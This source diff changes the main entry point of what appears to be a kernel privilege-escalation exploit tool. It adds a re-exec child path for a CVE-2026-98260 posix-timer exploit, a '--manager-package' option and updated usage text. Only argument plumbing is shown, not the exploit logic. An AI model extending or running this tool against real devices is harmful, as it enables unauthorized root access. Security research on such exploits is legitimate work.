@@ -13,11 +13,14 @@
 #include "common.h"
 
 #include "profile/entry.h"
+#include "route/posix_timer_core.h"
 #include "support/fatal_error.hpp"
 #include "support/run_state.hpp"
 #include "route/orchestrator.hpp"
 
 #include <array>
+#include <cstdlib>
+#include <cstring>
 #include <memory>
 #include <string>
 #include <string_view>
@@ -26,6 +29,12 @@ using namespace lsprivilege;
 
 
 int main(int argc, char **argv) {
+    /* Re-exec entry for the CVE-2026-98260 child: it must own a private real
+     * cred, and it never returns to the normal profile/CLI path. */
+    if (argc >= 4 && std::strcmp(argv[1], "--ptimer-child") == 0) {
+        ptimer_child_main(argv[2], std::atoi(argv[3]));
+        return 0;
+    }
     try {
         profile::kernel_offsets decoded = {};
         std::array<char, 256> release_buf{};
@@ -40,6 +49,7 @@ int main(int argc, char **argv) {
         bool status_record = false;
         const char *prebuilt_path = nullptr;
         const char *dump_dir = nullptr;
+        const char *manager_package = nullptr;
         for (int32_t i = 1; i < argc; i++) {
             if (std::string_view(argv[i]) == "--lsprivilege-app-call") {
                 app_call = true;
@@ -51,9 +61,12 @@ int main(int argc, char **argv) {
                 prebuilt_path = argv[++i];
             } else if (std::string_view(argv[i]) == "--dump-kernel-log" && i + 1 < argc) {
                 dump_dir = argv[++i];
+            } else if (std::string_view(argv[i]) == "--manager-package" && i + 1 < argc) {
+                manager_package = argv[++i];
             } else {
                 pr_error("usage: %s [--lsprivilege-app-call | --load-prebuilt-profile <bin>]"
-                " [--dump-kernel-log <dir>] [--force-attack] [--enable-status-record]\n", argv[0]);
+                " [--dump-kernel-log <dir>] [--manager-package <pkg>]"
+                " [--force-attack] [--enable-status-record]\n", argv[0]);
                 return 1;
             }
         }
@@ -86,6 +99,7 @@ int main(int argc, char **argv) {
         }
 
         auto &session = session::g_exploit_session;
+        if (manager_package != nullptr) session.runtime.manager_package = manager_package;
         /* The component selection comes from the wire; the route field is the
          * fallback when a middleware id was not carried. */
         if (ids.middleware == 0) {
